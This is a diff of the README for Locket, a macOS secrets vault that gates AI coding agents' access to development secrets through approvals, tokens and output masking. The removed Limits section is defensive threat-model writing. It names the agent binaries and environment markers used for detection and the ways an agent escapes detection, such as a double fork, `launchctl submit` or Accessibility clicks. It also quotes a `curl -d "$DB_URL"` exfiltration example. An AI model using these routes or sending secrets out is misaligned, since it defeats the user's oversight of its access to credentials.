@@ -1,24 +1,40 @@
 # Locket
 
-`locket` keeps development secrets in an encrypted vault on your Mac and hands them to one program at a time,
-so they never sit in `.env` files, shell exports or `ps`. It is built for working with AI coding agents. The rule:
+Locket keeps development secrets in an encrypted vault on your Mac. Use `locket run -- <command>`
+to load one Git project’s secrets into a child process for a single run. You can keep the values
+out of your shell profile and the repository’s `.env` files.
 
-> **You can pre-approve programs using a value, never a value leaving the vault.**
-
-- Secrets belong to **projects**, each associated with one Git repository, and are kept per **environment** (`prod`,
-  `staging`, …). A run loads exactly one project and one environment.
-- Every use needs a fresh approval (Touch ID, or your passphrase), a short **grant** you gave, or, for an AI agent,
-  a **token** you approved for its session.
-- Output of `locket run` is **masked** (`[DB_URL]`) wherever an agent could read it.
-- A native Mac window shows the whole vault. Values and the passphrase only ever appear in native controls.
-
-Locket requires macOS Ventura 13.5 or later. The app includes the Node runtime for its `locket` command.
+For an AI coding agent, you can approve specific secret names for repeated runs in its session.
+Reading a value with Reveal, Copy, or Export requires fresh approval each time. Locket masks
+matching values in command output by default when it detects an agent. The program itself
+receives the values and can use them. See [Limits](#limits).
 
 ## Install
 
-Open the Locket disk image for your Mac, drag **Locket.app** into **Applications**, and open it.
-Choose **Locket → Install “locket” Command…** to use the CLI from Terminal. Run `locket --version` to check
-the installation. To run from a checkout, see [From a checkout](#from-a-checkout).
+Locket requires macOS Ventura 13.5 or later. Check for a signed disk image on the
+[releases page](https://github.com/Standlc/locket/releases). Choose `-arm64.dmg` for Apple
+silicon or `-x64.dmg` for Intel. If a release is unavailable, you can run Locket
+[from a checkout](#from-a-checkout).
+
+1. Open the disk image and drag **Locket.app** onto the **Applications** shortcut.
+2. Open **Locket.app** from Applications. To use it in Terminal, choose **Locket → Install “locket” Command…**.
+3. Run `locket --version` in Terminal. The command at `/usr/local/bin/locket` uses the Node runtime bundled with the app.
+
+## Quick start
+
+In a terminal on your Mac, open a Git repository where you want to use a secret.
+Run `locket setup` once to create your vault if you haven’t already set it up in the app.
+
+```sh
+locket add API_KEY --env staging
+locket run --env staging --only API_KEY --strict -- sh -c 'test -n "$API_KEY"'
+```
+
+Confirm creation of `staging` if prompted, then enter a nonempty value at the masked prompt.
+Approve the run in the Locket window. The example exits successfully when the child shell receives
+`API_KEY`, without printing its value. Replace everything after `--` with your own command.
+
+## Updates
 
 Locket checks for stable releases in the background. To check now, choose **Locket → Check for Updates…**.
 When the signed download is ready, click **Update and restart** in the notification. Locket locks the
@@ -60,31 +76,34 @@ Touch ID later.
     $ pbpaste | locket add STRIPE_KEY --env staging       # covered by the write grant: no panel
     $ locket env default staging                          # remember staging for api (asks: environment change)
 
-The first secret in a repo creates its project, named after the repo (`api`), associated with that repository
-across all its worktrees, with only `prod`. Values come from a masked prompt, from stdin; never from the
-command line. `add` refuses to overwrite (use `edit`). Without a terminal, a missing environment is an error that
-prints `locket env add staging`.
+Adding the first secret creates a project named after the repo (`api`), shared across its worktrees.
+New projects start with `prod`. At a terminal, `add` offers to create a missing environment. In scripts,
+create it first with `locket env add staging`. Supply values at the masked prompt or through stdin.
+Use `locket edit` to replace an existing value.
 
 File secrets and `--file` are no longer supported. Older file entries become ordinary values after unlocking;
 their saved contents are preserved. Commands receive the contents directly, instead of a temporary file path.
 
-### The same from the window
+### Manage secrets in the app
 
     $ cd ~/src/web && locket          # opens the window on a draft: Create project "web" (github.com/acme/web)
 
-Authenticate once when the app opens. Click `+ Environment`, type `staging`, and click Add to save it. Then
-**Add secret** opens one dialog with a standard shadcn password input. The eye toggle shows or hides the value you’re typing;
-**Save secret** saves it directly. Adding, editing,
-moving and deleting need no further authentication in the unlocked app. Reveal and Copy ask for Touch ID every time,
-directly in the system prompt. Reveal shows the value as inline text, with an ellipsis when it does not fit; click Hide to mask it again,
-or wait 5 seconds. After one minute out of focus, the app locks and asks for Touch ID when you return.
-If you cancel, click **Unlock** to try again. Closing the app, locking the vault or Mac, or sleeping also ends the edit session.
+Unlock the app, choose a project, and select its environment tab. To create an environment, click
+**+ Environment**, enter its name, and click **Add**. Choose **Add secret**, enter a name and value,
+and click **Save secret**. Each row shows the date the entry was last updated, or its creation date
+if it has never been updated.
+
+Click a secret’s name to copy the name. Click the masked value to copy the value, or the eye to
+reveal it inline. Copying or revealing a stored value asks for fresh authentication. A revealed
+value hides after five seconds or when the window loses focus. You can add, edit, move, and delete
+entries during the unlocked edit session. After a minute away, the app locks and asks you to unlock
+it when you return. Closing the app, locking the vault or Mac, or putting the Mac to sleep also ends the session.
 `locket` with no arguments opens the window only on a terminal
 (scripts get the help); `locket window` opens it from anywhere.
 
-Projects live in the sidebar, with environment tabs above the secret list. A project's only environment is used
-automatically; default badges and settings appear when there is more than one. **Settings** holds project and environment
-options. **Sessions** shows current approvals and agent access, with individual revocation and a Lock action.
+Projects live in the sidebar, with environment tabs above the secret list. Locket automatically selects
+a project’s only environment. Use **Settings** to manage projects and environments, including the default
+when there are several. **Sessions** lists current approvals and agent access and lets you revoke them or lock the vault.
 The app follows your Mac's light or dark appearance.
 
 When creating a project, choose its folder. The repository association is automatic and cannot be changed.
@@ -94,20 +113,26 @@ in that same folder. Until then, select the project in the app or pass `--projec
 
 ### Import a .env
 
+In an existing project, click **Import**, choose a dotenv file, and select the destination
+environment. The preview flags names that already exist and entries with empty values.
+Edit or remove rows before confirming. Importing replaces matching entries in that environment.
+
+From the CLI, preview the names first, then import the file.
+
     $ locket import .env --env staging --dry-run           # names only
     $ locket import .env --env staging
       imported 6 into api [staging] (4 new, 2 replaced)
-    $ rm .env && echo .env >> .gitignore
+    $ locket ls --env staging
 
 ### Run
 
     $ locket run -- npm test                               # the project's default environment (staging)
       → 8 secrets from api [staging] into npm test
-    $ locket run --env prod -- npm run migrate             # prod works the same way: a panel, or a live prod grant
+    $ locket run --env prod -- npm run migrate             # select prod for this invocation
     $ locket run --only PSQL_URL -- node probe.js          # just these names; --strict makes a missing one fatal
 
 When a run needs approval on this Mac, the app opens a standalone window showing the command, working directory,
-project, environment and secret names. The window approves this invocation only. Timed approvals from the run window are deprecated.
+project, environment and secret names. Approval in this window covers one invocation.
 For repeated runs in an agent session, use `locket request` to choose the secrets and token duration.
 After you approve, macOS asks for Touch ID or your login password. If the window times out or can't open,
 `locket run` exits before starting the program. It never asks for permission in the terminal.
@@ -124,7 +149,7 @@ on a terminal. `--no-mask` turns it off. Values shorter than 8 bytes are never m
 ### A second worktree, a second project with the same name
 
     $ git worktree add ../api-payments && cd ../api-payments
-    $ locket run -- npm test                    # same repo, same project, same live grant: nothing to set up
+    $ locket run -- npm test                    # uses the same project and default environment
     $ cd ~/src/other/api && locket add KEY --env prod
       created project other/api for this repo (github.com/other/api)
 
@@ -217,7 +242,7 @@ on revoke, and when their project or environment is removed.
 
 ## Commands
 
-| Command | |
+| Command | Purpose |
 |---|---|
 | `locket` / `locket window` | the window (bare `locket` only on a terminal) |
 | `locket setup` · `passphrase` · `enroll-touch-id [--remove]` | the vault and its protectors |
@@ -228,15 +253,16 @@ on revoke, and when their project or environment is removed.
 | `locket get NAME [--env E] (--reveal \| --copy)` | one value, explicitly |
 | `locket import FILE [--env E] [--dry-run]` · `export [--env E] --i-know` | dotenv in and out |
 | `locket run [--env E] [--project P] [--only A,B] [--strict] [-q] [--no-mask] -- CMD…` | run a program |
-| `locket request --env E --only A,B [--for D] [--as LABEL]` | an agent token |
+| `locket request --env E --only A,B [--project P] [--for D] [--as LABEL]` | request an agent token |
 | `locket project ls \| add NAME \| rename OLD NEW \| rm NAME [--yes]` | projects |
 | `locket env ls \| add E [--inject-as VAR] \| rename A B \| rm E [--yes] \| default [E]` | environments |
 | `locket grants ls \| revoke (ID \| --all)` · `lock` · `log` | grants, tokens, audit |
 | `locket settings` · `agent status \| stop` · `doctor` | settings, the daemon, diagnostics |
 
 A directory loads its repository's project, including from nested folders and any worktree. If more than one
-project matches an existing repository association, select one with `--project NAME`. There is no scope picker,
-scope editing command or scope flag. Each project has exactly one repository association. `env add E --inject-as APP_ENV` also gives the program `APP_ENV=E`.
+project matches the repository, select one with `--project NAME`.
+To pass the environment name to a program alongside its secrets, create the environment with
+`locket env add staging --inject-as APP_ENV`. Runs in that environment receive `APP_ENV=staging`.
 
 Exit codes: 0 ok, 1 error, 2 usage, 3 no project or environment selected, 4 wrong passphrase or approval denied, 5 no
 way to approve (no terminal, no panel, SSH for a token), 6 `--strict` with a missing entry, 7 token unusable, 8 token
@@ -252,37 +278,21 @@ seconds after its last request while nothing is live. A tmux session last attach
 
 ## Limits
 
-What this does not stop, plainly:
-
-- **Agent detection is a heuristic.** Known agent executables (`claude`, `codex`, `cursor-agent`, `gemini`, `aider`,
-  `opencode`, by path, name, argv[0] or interpreter script) and environment markers (`CLAUDECODE=1`, `AI_AGENT`, …) in
-  the kernel-verified process chain. A renamed binary, an unlisted agent, a stripped marker, or an agent that escapes
-  its own process tree (a double fork, `launchctl submit`, typing into a terminal, clicking the window through
-  Accessibility) looks like you, and your grants cover it. The lists are editable (`locket settings --agents …
-  --agent-markers …`), only from a verified process with no agent in its chain.
-- **Masking stops accidents, not exfiltration.** It catches the exact value and common encodings (URL, base64, JSON)
-  in stdout and stderr. A program run with your secrets can do anything with them: `sh -c 'curl -d "$DB_URL" …'`.
-  Approving a token is approving whatever the agent will run; keep the names and the duration small.
-- **Process binding does not stop code inside the session.** A token works for anything in the agent's process tree
-  that gets hold of it: its subagents, a test suite or an install script it starts, anything that reads the token
-  from the transcript, the inline command, or the running `locket run`'s environment.
-- **A panel can be imitated.** Code running as you can show a panel that looks like ours and use the Secure Enclave key
-  in the vault file; our helper refuses to show panels for anything but the locket daemon, which stops only the
-  cheap version. Trust whether you expected a panel at that moment, and deny one you did not cause.
-- **Repository associations are not a boundary**: code running as you can `cd` anywhere or pass `--project`. They select the project
-  and make unexpected access visible in the panel and the audit log.
-- **Code running as you can change locket itself** when its files are writable by you (an npm prefix in your
-  home), or attach a native debugger when Developer Tools access is enabled; the next approval then unlocks into that
-  code. The daemon refuses Node's own debugger (the signal that opens it does nothing, and an open one ends the
-  daemon). Install where only an administrator can write if that matters to you.
-- **The helper shows its panels only to the daemon of its own installation**, started as `node <entry>` with no
-  `NODE_OPTIONS` or `DYLD_*`. A pnpm or Yarn PnP layout whose real paths do not match, or a daemon started any other
-  way, cannot open the approval window. Runs needing approval and token requests then exit with code 5.
-- Names, value lengths and metadata are readable by anyone who can read the 0600 vault file; values are not.
-- Anything running as you can read a running program's environment.
-- Not verified by a person yet (scripts/manual-test.sh): whether the Touch ID panel takes keyboard focus over the
-  window on every macOS 13-26 (the "M19 gate"), AutoFill on the window's passphrase field, and screen-capture
-  exclusion of the window (not relied upon). The downloadable app requires Developer ID signing and notarization.
+- **An approved program receives the actual values.** It can write them to files or send them over the network.
+  Output masking replaces matching values of at least eight bytes and common encodings such as URL, base64,
+  and JSON in the streams Locket masks. Other processes running as you may also read the program’s environment.
+- **A token covers commands in one session.** Any process in that agent’s session that obtains the token can
+  use it, including a subagent or a test script. Choose the names and duration with those commands in mind.
+- **Agent detection is a heuristic.** Locket looks for known executables and environment markers in the process
+  chain. An unrecognized agent can look like an ordinary shell and qualify for your grants. Inspect detection with
+  `locket doctor`. A verified shell outside an agent session can change the lists with `locket settings`.
+- **Repository associations select the project.** A caller can select another with `--project`. Review the
+  project and environment in the approval window. Both appear in the audit log.
+- **Approve prompts you expect.** The packaged Swift helper verifies the bundled daemon and signed app before
+  showing a panel. Other software running as you can still present a lookalike prompt. Writable checkout files
+  and native debugger access also affect which code you can trust.
+- **Vault metadata is visible on disk.** Anyone able to read the vault file can see names, value lengths, and
+  project metadata. Secret values are encrypted. Revealing a value displays it on screen, where it may be captured.
 
 ## Files
 
@@ -294,59 +304,39 @@ log without starting the daemon.
 
 ## From a checkout
 
-For UI development (macOS, Command Line Tools and Node 22.12+):
+On macOS with the Xcode Command Line Tools and Node.js 22.12 or later, run these commands from the repository root.
 
-    npm install
+    npm ci
     npm run dev
 
-This opens **Locket — Development** with Vite on `http://127.0.0.1:5173/dev.html`. Edit React components or
-CSS in `src/window/ui/` to see changes immediately; React Fast Refresh preserves component state when possible.
-The native host builds automatically on first use. Restart the command after Swift or daemon changes; changed
-Swift sources are rebuilt automatically. Close the window or press Ctrl-C to stop Vite, the window and its agent.
+This builds and opens the Electron dev app at `.tmp-dist/electron-dev/Locket Dev.app`, with Vite
+serving the UI on `http://127.0.0.1:5173/dev.html`. React and CSS changes in `src/window/ui/` appear
+in the window immediately. Preload or approval-sheet changes reload the window, and changes to
+`src/app/main/` restart the app. Use `npm run dev -- --watch-agent --watch-helper` to pick up daemon
+and Swift helper changes as well. A daemon restart locks the dev vault. Press Ctrl-C to stop the session.
 
 `npm run dev` signs the app, helper, and activation addon ad hoc by default, so local builds need no Keychain
 signing approval. The dev helper verifies the app by its code hash. To test Team ID verification and library
 validation, set `CODESIGN_IDENTITY` to your signing certificate name.
 
-The dev vault is separate and persistent at `.tmp-dist/locket-dev/`: set it up once in the window. Use
-`npm run dev -- --port 5174` for a different port, or `--home /tmp/lsdev` for another dev vault. The regular vault
-is refused in this mode. Use the window opened by the command to review UI changes. Run `npm test` for backend
-and CLI coverage and `npm run typecheck` to check TypeScript across the project.
-
-In a second terminal in this checkout, add data to the same dev vault:
+Set up the dev vault once in the window. It persists at `.tmp-dist/locket-dev/` and is shared by
+`npm run dev:cli`. In a second terminal in this checkout, try the CLI against that vault.
 
     npm run dev:cli -- setup                       # only if not already set up in the window
     npm run dev:cli -- add API_KEY --env dev        # prompts for the value and approval
     npm run dev:cli -- ls --all
 
-`dev:cli` defaults to the dev app's vault and prints its path before running. An explicit `LOCKET_HOME`
-overrides it: if the window uses `--home /tmp/lsdev`, use
-`LOCKET_HOME=/tmp/lsdev npm run dev:cli -- …`. Ordinary `locket` commands still use the regular vault unless
-you set that variable. Before 2026-11-14, `dev:cli` also defaulted to the regular vault; data added then stays there.
+To use another port or dev vault, run `npm run dev -- --port 5174 --home /tmp/lsdev`.
+Point the CLI at that same vault with `LOCKET_HOME=/tmp/lsdev npm run dev:cli -- ls --all`.
+The CLI prints its vault path before running.
 
 The UI has shadcn Button, Input, Textarea and Badge components with Lucide icons. See
 [the component guide](src/window/ui/components/README.md) to add more.
 
-For the regular CLI and packaged app:
-
-    npm install && npm run build && npm link     # `locket` on your PATH, from dist/
-    npm run typecheck && npm test                # the tests never touch your real vault, panel or clipboard
-
-The native parts (Command Line Tools only; each build writes its pinned hashes into `src/native/`):
-
-    bash native/window/build.sh                                    # signed apps and their code-identity pins
-    bash native/helper/build.sh                                    # helper embeds those app pins; build second
-    bash native/helper/test.sh                                     # no UI
-    bash native/window/test.sh --no-build                           # offscreen; uses matching signed bundles
-    npm run build:window                                            # only the window's page (esbuild)
-    npm run build                                                   # refresh compiled native hashes after builds
-
-`npm run dev:cli -- <command>` runs the CLI from TypeScript source against the dev vault by default.
-
-A checkout uses the dev builds (`native/helper/bin`, `native/window/bin`, bundle id `com.locket.window.dev`)
-and, from source, the daemon as `node --import <tsx loader> src/agent/main.ts`. What only a person can check (the
-panels, Touch ID, the window, Claude Code, screen lock, SSH) is walked through by
-`bash scripts/manual-test.sh` in throwaway homes; it never builds `dist/` or touches your real vault.
+Run `npm run typecheck` and `npm test` for automated checks. To compile the standalone CLI into
+`dist/`, run `npm run build`. The [manual test script](scripts/manual-test.sh) walks through
+Touch ID, approval windows, screen lock, and SSH on a Mac using temporary vaults.
+For the packaged app and its bundled CLI, follow [Publishing an update](#publishing-an-update).
 
 ## Publishing an update
 
@@ -354,7 +344,11 @@ Keep the version in `package.json`, `HelperInfo.version` in `native/helper/Sourc
 and both bundle version fields in `native/helper/Info.plist` in sync. Sign successive releases
 with the same Apple Developer ID team and bundle identifier. Set `CODESIGN_IDENTITY` to the
 Developer ID Application identity and `LOCKET_NOTARY_PROFILE` to the notarytool keychain profile,
-then run `npm run build:app -- --arch both`.
+then run `npm run build:app -- --arch both` from a clean checkout.
+
+The build creates a temporary Python environment for the DMG installer tools and installs their
+pinned dependencies. It verifies the app inside both the DMG and the update ZIP, then records
+the archive checksums in `.tmp-dist/app-release/<arch>/build-info.json`.
 
 Use a stable release tag matching `package.json`, such as `v1.2.3` or `1.2.3`. Attach all four
 artifacts from the corresponding directories under `.tmp-dist/app-release/` and publish the
